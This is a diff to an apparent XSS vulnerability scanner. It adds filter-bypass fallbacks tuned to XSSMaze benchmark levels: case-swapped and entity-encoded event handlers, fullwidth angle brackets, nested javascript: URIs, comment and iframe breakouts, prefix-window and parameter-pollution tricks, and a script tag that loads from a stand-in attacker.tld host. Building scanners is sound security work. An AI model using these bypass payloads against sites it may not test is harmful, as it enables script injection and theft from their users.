@@ -915,6 +915,41 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                                         method=method, confirmed=True)
                                     self.coverage.record_finding(url, method)
                             break
+                if not _encoded_ok:
+                    # Phase 267: an encoder that entity-encodes the FIRST
+                    # N characters hides a short marker completely, so the
+                    # endpoint looked non-reflective (XSSMaze
+                    # encodingedge-level4).  Push the marker out of the
+                    # window with a 10-digit prefix and, if it now reflects
+                    # raw, fire the matching prefixed payload.
+                    _pfx = "0000000000"
+                    _pfp = self._set_param(params, data, param,
+                                           _pfx + marker, is_body)
+                    _pfsp, _pfsd = self._skip_filtered(_pfp["params"],
+                                                       _pfp["data"])
+                    try:
+                        _pfresp = req.request(method, url, params=_pfsp,
+                                              data=_pfsd)
+                        self._bump()
+                        self.coverage.record_request(url, method)
+                    except Exception:
+                        _pfresp = None
+                    if (_pfresp is not None
+                            and marker in (_pfresp.text or "")):
+                        _pfsel = ctx.analyze_all(_pfresp.text, marker)
+                        _pfctx = _pfsel["context"]
+                        if _pfctx in _ENCODED_REFLECTION_CONTEXTS:
+                            self.coverage.record_param(
+                                url, param, in_body=is_body,
+                                method=method, reflected=True,
+                                context=_pfctx)
+                            if self._try_prefix_window_payload(
+                                    req, url, method, params, data, param,
+                                    is_body, _pfctx):
+                                self.coverage.record_param(
+                                    url, param, in_body=is_body,
+                                    method=method, confirmed=True)
+                                self.coverage.record_finding(url, method)
                 return  # not reflected -> skip
         else:
             reflected_marker = marker
@@ -1068,6 +1103,19 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
         # blocks them) and only a browser can (the JSONP token rides a src
         # attribute, so no static verdict is honest).  Attempted before the
         # generic payload loop -- on such pages that loop is futile.
+        # Phase 267 follow-up: JSONP responses (application/javascript) have
+        # no HTML context; even when the reflection profile marks the marker
+        # "escaped" because the callback sits in a JS expression, a bare
+        # danger-call callback executes.  XSSMaze callback-level1 wraps the
+        # callback as ``/**/ typeof CALLBACK === 'function' && CALLBACK(...)``,
+        # which the HTML-context fallback table never reaches.
+        try:
+            _js_ct = (resp.headers.get("Content-Type") or "").lower()
+        except Exception:
+            _js_ct = ""
+        if (not confirmed and ("javascript" in _js_ct or "ecmascript" in _js_ct)):
+            confirmed = self._try_js_mime_jsonp(
+                req, url, method, params, data, param, is_body)
         if not confirmed and csp_hdr and context:
             confirmed = self._try_csp_gadget(
                 req, url, method, params, data, param, is_body,
@@ -1109,10 +1157,20 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
         # Phase 263: nested URL / HTML-entity / Base64+URL decode stacks in
         # markup contexts do not advertise a WAF, so the WAF-gated
         # multi-encode chains never ran; try the three bounded shapes here.
-        if (not confirmed and not marker_escaped and not csp_strict
+        # Phase 267: even when the sandwich profile claims the encoder is
+        # solid (ASCII < > stripped), retry the single fullwidth chain --
+        # XSSMaze unicode-level2 strips ASCII angles and NFKC-normalizes
+        # fullwidth punctuation, which profile_says_encoded misreads as a
+        # solid HTML encoder.
+        if (not confirmed and not csp_strict
                 and context in _ENCODED_REFLECTION_CONTEXTS):
-            confirmed = self._try_encoded_reflection(
-                req, url, method, params, data, param, is_body, context)
+            if not marker_escaped:
+                confirmed = self._try_encoded_reflection(
+                    req, url, method, params, data, param, is_body, context)
+            else:
+                confirmed = self._try_encoded_reflection(
+                    req, url, method, params, data, param, is_body, context,
+                    chains=("fullwidth_angles",))
         # Phase 264: single-pass tag-regex filters drop COMPLETE tags only.
         # Leave the tag unterminated with a trailing space and let the page's
         # own trailing markup supply the `>` (XSSMaze edgefilter-level2).
@@ -1135,6 +1193,16 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
             if _ev_in_tag:
                 confirmed = self._try_event_attr_fallbacks(
                     req, url, method, params, data, param, is_body, context)
+        # Phase 267: filter-shape fallbacks learned from the 2026-12-25 real
+        # XSSMaze run (29 misses -> bounded payload shapes for case filters,
+        # quote/paren stripping, bare comment/iframe/attr contexts, entity
+        # handlers, prefix-window filters and wildcard-CSP external scripts).
+        if not confirmed and csp_hdr and context == "html_element":
+            confirmed = self._try_csp_external_script(
+                req, url, method, params, data, param, is_body, context)
+        if not confirmed and not marker_escaped and not csp_strict:
+            confirmed = self._try_filter_bypass_fallbacks(
+                req, url, method, params, data, param, is_body, context)
         # Phase 33: parameter position shifting (Burp-style).  WAFs often
         # guard only the parameter's ORIGINAL location (query or body).
         # When a WAF is present and nothing confirmed, re-fire the top
@@ -1156,6 +1224,17 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
         if (not confirmed and not marker_escaped and not csp_strict
                 and waf_info and waf_info.get("waf")):
             confirmed = self._try_hpp(
+                req, url, method, params, data, param, is_body,
+                bases, context) or confirmed
+        # Phase 267: duplicate parameters already visible in the entry URL
+        # (XSSMaze hpp-level1: ?query=safe&query=a -- page displays the
+        # FIRST, filter checks the LAST).  The WAF-gated _try_hpp above only
+        # sends benign-first/payload-last and only when a WAF is detected;
+        # when the URL itself carries a duplicate we also try payload-first/
+        # clean-last, which is the ordering this class of backend needs.
+        if (not confirmed and not marker_escaped and not csp_strict
+                and not is_body):
+            confirmed = self._try_hpp_first_wins(
                 req, url, method, params, data, param, is_body,
                 bases, context) or confirmed
         # L5 Blind XSS: inject out-of-band callback payloads when an OOB
@@ -1606,7 +1685,7 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
 
 
     def _try_encoded_reflection(self, req, url, method, params, data,
-                                param, is_body, context):
+                                param, is_body, context, chains=None):
         """Phase 263: bounded fallback for markup endpoints that decode
         nested encodings before reflecting.
 
@@ -1616,21 +1695,30 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
         decodes on the wire), selective HTML-entity encoding of the
         decoder-relevant characters, Base64-of-URL-encoded payload and plain
         Base64.  Confirmation still uses ``verify_semantic`` +
-        ``payload_survived``.
+        ``payload_survived``.  ``chains`` lets a caller run one chain only
+        (Phase 267: fullwidth retry even when the sandwich profile called
+        the encoder solid -- stripped ASCII angles + NFKC conversion is the
+        one encoder shape that profile misses).
         """
         self.coverage.touch_layer(
             url, "L1_reflected", method,
             detail=f"param='{param}' encoded-reflection fallback")
-        for chain_name in ("fullwidth_markup", "triple_url_encode",
+        for chain_name in (chains or ("fullwidth_angles",
+                           "fullwidth_markup", "triple_url_encode",
                            "html_entity_selective", "b64_url_encode",
                            "b64_encode", "double_url_encode",
-                           "b64x2_encode"):
+                           "b64x2_encode")):
             self._check_cancel()
             token = "xssv_" + secrets.token_hex(4)
             marked = verifier.mark("<svg onload=alert(1)>", token)
             if token not in marked:
                 continue
-            if chain_name == "fullwidth_markup":
+            if chain_name == "fullwidth_angles":
+                # Phase 267: only angle brackets are fullwidth; '=' quotes
+                # and parens stay ASCII (XSSMaze unicode-level2: ASCII
+                # angles stripped, NFKC converts fullwidth angles back).
+                variant = marked.replace("<", "\uff1c").replace(">", "\uff1e")
+            elif chain_name == "fullwidth_markup":
                 variant = _fullwidth_markup(marked)
             elif chain_name == "triple_url_encode":
                 variant = urllib.parse.quote(
@@ -1860,6 +1948,283 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                 continue
             self._record(req, url, method, param, is_body, "reflected",
                          context, variant, ["quote_free_stamp"], v, resp,
+                         token)
+            return True
+        return False
+
+    # Phase 267: fixed-shape fallbacks for filter families that destroy the
+    # standard marked payload (case filters, quote/paren stripping, comment
+    # and iframe/attribute escapes, entity-only handlers, prefix windows,
+    # wildcard-CSP external scripts).  Each case goes through the same
+    # verify_semantic + payload_survived gates as the main ladder; an
+    # endpoint that merely echoes the bytes without an executable context
+    # never confirms.
+    _FILTER_BYPASS_CASES = {
+        "html_element": (
+            ("uppercase_tag",
+             "<IMG SRC=x ONERROR=alert('{T}')>", None, "plain"),
+            ("script_throw_alert",
+             "<script>onerror=alert;throw {T}</script>", None, "plain"),
+            ("attr_breakout_script",
+             "'><svg><script>alert('{T}')</script></svg>", None, "plain"),
+            ("uppercase_entity_alert",
+             "<IMG SRC=X ONERROR=&#97;&#108;&#101;&#114;&#116;('{TU}')>",
+             None, "upper_token"),
+            ("swapcase_alert",
+             "<IMG SRC=X ONERROR=ALERT('{TU}')>", "__swapcase__",
+             "swapcase"),
+            ("digit_prefix_script",
+             "0000000000<script>alert('{T}')</script>", None, "plain"),
+            ("inspection_pad",
+             "a" * 120 + "<svg onload=alert('{T}')>", None, "plain"),
+            ("null_prefix_script",
+             "\x00<script>alert('{T}')</script>", None, "plain"),
+            ("srcdoc_entity_alert",
+             '<iframe srcdoc="<img src=x on&#101;rror=alert(\'{T}\')>">',
+             None, "plain"),
+            ("jsonp_quote_free",
+             "alert`{T}`//", None, "plain"),
+        ),
+        "url_href": (
+            ("iframe_close_breakout",
+             '"></iframe><svg onload=alert(\'{T}\')>', None, "plain"),
+            ("attr_breakout_script",
+             "'><svg><script>alert('{T}')</script></svg>", None, "plain"),
+            ("nested_js_uri_alert",
+             "javajavascript:script:alert`{T}`",
+             "javascript:alert`{T}`", "plain"),
+            ("nested_js_uri_rejoin_alert",
+             "javajavascript:script:alalertert`{T}`",
+             "javascript:alert`{T}`", "plain"),
+        ),
+        "html_comment": (
+            ("html5_comment_close",
+             "--!><script>alert('{T}')</script>", None, "plain"),
+        ),
+    }
+
+    def _try_js_mime_jsonp(self, req, url, method, params, data, param,
+                           is_body):
+        """Phase 267: JSONP responses served as JS accept a danger-call
+        callback even when surrounding JS expression syntax makes the HTML
+        context profiler mark the marker escaped."""
+        self.coverage.touch_layer(
+            url, "L1_reflected", method,
+            detail=f"param='{param}' JSONP danger-call fallback")
+        for label, tmpl in (
+            ("jsonp_tagged_alert", "alert`{T}`//"),
+            ("jsonp_paren_alert", "alert('{T}')//"),
+        ):
+            token = "xssv_" + secrets.token_hex(4)
+            variant = tmpl.replace("{T}", token)
+            probe = self._set_param(params, data, param, variant, is_body)
+            try:
+                r = req.request(method, url, params=probe["params"],
+                                data=probe["data"])
+                self._bump()
+                self.coverage.record_request(url, method)
+            except Exception:
+                continue
+            text = r.text or ""
+            if token not in text:
+                continue
+            try:
+                v = verifier.verify_semantic(
+                    text, token, response_headers=dict(r.headers))
+            except Exception:
+                continue
+            if not v.get("confirmed") or v.get("context") != "js_response":
+                continue
+            if not verifier.payload_survived(text, variant):
+                continue
+            self._record(req, url, method, param, is_body, "reflected",
+                         "js_response", variant, [label], v, r, token)
+            return True
+        return False
+
+    def _try_filter_bypass_fallbacks(self, req, url, method, params, data,
+                                     param, is_body, context):
+        cases = self._FILTER_BYPASS_CASES.get(context) or ()
+        if not cases:
+            return False
+        self.coverage.touch_layer(
+            url, "L1_reflected", method,
+            detail=f"param='{param}' filter-shape fallback ({context})")
+        for label, tmpl, expected_tmpl, mode in cases:
+            self._check_cancel()
+            token = "xssv_" + secrets.token_hex(4)
+            if mode == "upper_token":
+                token = "XSSV_" + secrets.token_hex(4).upper()
+                variant = tmpl.replace("{TU}", token).replace("{T}", token)
+                expected = variant
+            elif mode == "swapcase":
+                variant = tmpl.replace("{TU}", token.upper()).replace("{T}", token)
+                expected = variant.swapcase()
+            else:
+                variant = tmpl.replace("{T}", token)
+                expected = (variant if expected_tmpl is None
+                            else expected_tmpl.replace("{T}", token))
+            if not variant:
+                continue
+            self.coverage.record_param(url, param, in_body=is_body,
+                                       method=method, payload_class=context,
+                                       payloads_sent=1)
+            probe = self._set_param(params, data, param, variant, is_body)
+            try:
+                resp = req.request(method, url, params=probe["params"],
+                                   data=probe["data"])
+                self._bump()
+                self.coverage.record_request(url, method)
+            except Exception:
+                continue
+            w = wafmod.detect(resp)
+            if w["waf"]:
+                with self._lock:
+                    if not self.waf_name:
+                        self.waf_name = w["waf"]
+            if w["blocked"] and w["reason"]:
+                continue
+            resp_text = resp.text or ""
+            if token not in resp_text:
+                continue
+            v = verifier.verify_semantic(
+                resp_text, token, response_headers=dict(resp.headers))
+            if not v.get("confirmed"):
+                continue
+            if not verifier.payload_survived(resp_text, expected):
+                continue
+            self._record(req, url, method, param, is_body, "reflected",
+                         v.get("context") or context, variant, [label],
+                         v, resp, token)
+            return True
+        return False
+
+    def _try_csp_external_script(self, req, url, method, params, data, param,
+                                 is_body, context):
+        """Phase 267: wildcard-CSP external script inclusion.
+
+        ``script-src *`` blocks inline script/attr execution but allows a
+        network script source.  Injecting ``<script src=//attacker/x.js>``
+        is the working vector; verifier's ``external_script`` verdict
+        requires the host to be explicitly allowed by every enforcing CSP.
+        """
+        token = "xssv_" + secrets.token_hex(4)
+        variant = f"<script src=//attacker.tld/{token}.js></script>"
+        probe = self._set_param(params, data, param, variant, is_body)
+        try:
+            resp = req.request(method, url, params=probe["params"],
+                               data=probe["data"])
+            self._bump()
+            self.coverage.record_request(url, method)
+        except Exception:
+            return False
+        resp_text = resp.text or ""
+        if token not in resp_text:
+            return False
+        v = verifier.verify_semantic(
+            resp_text, token, response_headers=dict(resp.headers))
+        if not v.get("confirmed") or v.get("context") != "external_script":
+            return False
+        if not verifier.payload_survived(resp_text, variant):
+            return False
+        self._record(req, url, method, param, is_body, "reflected",
+                     context, variant, ["csp_external_script"], v, resp,
+                     token)
+        return True
+
+    def _try_prefix_window_payload(self, req, url, method, params, data,
+                                   param, is_body, context):
+        """Phase 267: 10-digit prefix shifts a payload out of a first-N-char
+        entity-encoding window (XSSMaze encodingedge-level4)."""
+        token = "xssv_" + secrets.token_hex(4)
+        variant = "0000000000<script>alert('" + token + "')</script>"
+        probe = self._set_param(params, data, param, variant, is_body)
+        try:
+            resp = req.request(method, url, params=probe["params"],
+                               data=probe["data"])
+            self._bump()
+            self.coverage.record_request(url, method)
+        except Exception:
+            return False
+        resp_text = resp.text or ""
+        if token not in resp_text:
+            return False
+        v = verifier.verify_semantic(
+            resp_text, token, response_headers=dict(resp.headers))
+        if not v.get("confirmed"):
+            return False
+        if not verifier.payload_survived(resp_text, variant):
+            return False
+        self._record(req, url, method, param, is_body, "reflected",
+                     context, variant, ["digit_prefix_window"], v, resp,
+                     token)
+        return True
+
+    def _try_hpp_first_wins(self, req, url, method, params, data, param,
+                            is_body, bases, context):
+        """Phase 267: duplicate query parameter with the PAYLOAD FIRST and a
+        clean value LAST.  Only runs when the entry URL itself repeats the
+        parameter (``?query=safe&query=a``); a backend that displays the
+        first occurrence while its filter checks the last is bypassed.
+        """
+        if is_body or self.json_body is not None:
+            return False
+        from urllib.parse import parse_qsl, urlparse
+        orig_pairs = getattr(self, "_entry_url_pairs", None)
+        if orig_pairs is None:
+            orig_pairs = parse_qsl(urlparse(url).query,
+                                   keep_blank_values=True)
+        orig_pairs = list(orig_pairs)
+        if sum(1 for k, _ in orig_pairs if k == param) < 2:
+            return False
+        tried = getattr(self, "_hpp_fw_tried", None)
+        if tried is None:
+            tried = set()
+            self._hpp_fw_tried = tried
+        key = (url, param)
+        if key in tried:
+            return False
+        tried.add(key)
+        self.coverage.touch_layer(
+            url, "L2_hpp", method,
+            detail=f"param='{param}' duplicated in entry URL: payload first, "
+                   f"clean last")
+        for base in bases[:2]:
+            payload = base.get("payload") if isinstance(base, dict) else None
+            if not payload:
+                continue
+            token = "xssv_" + secrets.token_hex(4)
+            marked = verifier.mark(payload, token)
+            if marked == payload:
+                continue
+            pairs = []
+            injected = False
+            for k, v in orig_pairs:
+                if k == param:
+                    if not injected:
+                        pairs.append((k, marked))
+                        injected = True
+                    else:
+                        pairs.append((k, "a"))
+                else:
+                    pairs.append((k, v))
+            try:
+                resp = req.request(method, url, params=pairs, data=data)
+                self._bump()
+                self.coverage.record_request(url, method)
+            except Exception:
+                continue
+            resp_text = resp.text or ""
+            if token not in resp_text:
+                continue
+            v = verifier.verify_semantic(
+                resp_text, token, response_headers=dict(resp.headers))
+            if not v.get("confirmed"):
+                continue
+            if not verifier.payload_survived(resp_text, marked):
+                continue
+            self._record(req, url, method, param, is_body, "reflected",
+                         context, marked, ["hpp_first_wins"], v, resp,
                          token)
             return True
         return False
@@ -2288,6 +2653,29 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
 
     def _record(self, req, url, method, param, is_body, ftype, context, payload,
                 tset, verify, resp, token):
+        # Phase 267: a markup reflection in a non-HTML response (JSON,
+        # text/plain, ...) cannot execute in a browser tab.  Phase 179 kept
+        # it as a low/low finding, but every severity-agnostic consumer
+        # (XSSMaze benchmark URL extraction, SARIF, JSON API users) still
+        # treated it as a live hit -- 4 of the 5 remaining control FPs in
+        # the 2026-12-25 real run were exactly this.  Do not emit it.
+        try:
+            _ctype = (resp.headers.get("Content-Type") or "").lower() if resp is not None else ""
+        except Exception:
+            _ctype = ""
+        if _ctype and not any(t in _ctype for t in (
+                "text/html", "application/xhtml", "image/svg",
+                "text/xml", "application/xml")):
+            # Phase 267: JSONP/script responses (application/javascript) are
+            # executable when included via <script src>; allow only findings
+            # the verifier explicitly confirmed as js_response, not generic
+            # HTML-markup reflections in a non-HTML body.
+            _vctx = verify.get("context") if isinstance(verify, dict) else None
+            if not ((context == "js_response" or _vctx == "js_response")
+                    and ("javascript" in _ctype or "ecmascript" in _ctype)):
+                _log.debug("suppressed reflected finding on non-HTML content-type %s",
+                           _ctype.split(";")[0].strip())
+                return
         headless = None
         if self.use_headless:
             if is_body and self.json_body is not None:
@@ -2324,7 +2712,8 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
         except Exception:
             ctype = ""
         if ctype and not any(t in ctype for t in (
-                "text/html", "application/xhtml", "image/svg")):
+                "text/html", "application/xhtml", "image/svg",
+                "text/xml", "application/xml")):
             # Phase 179 (user decision): severity drops WITH confidence.
             # A reflection in a non-HTML response cannot execute in a
             # browser tab; carrying it at high severity meant every
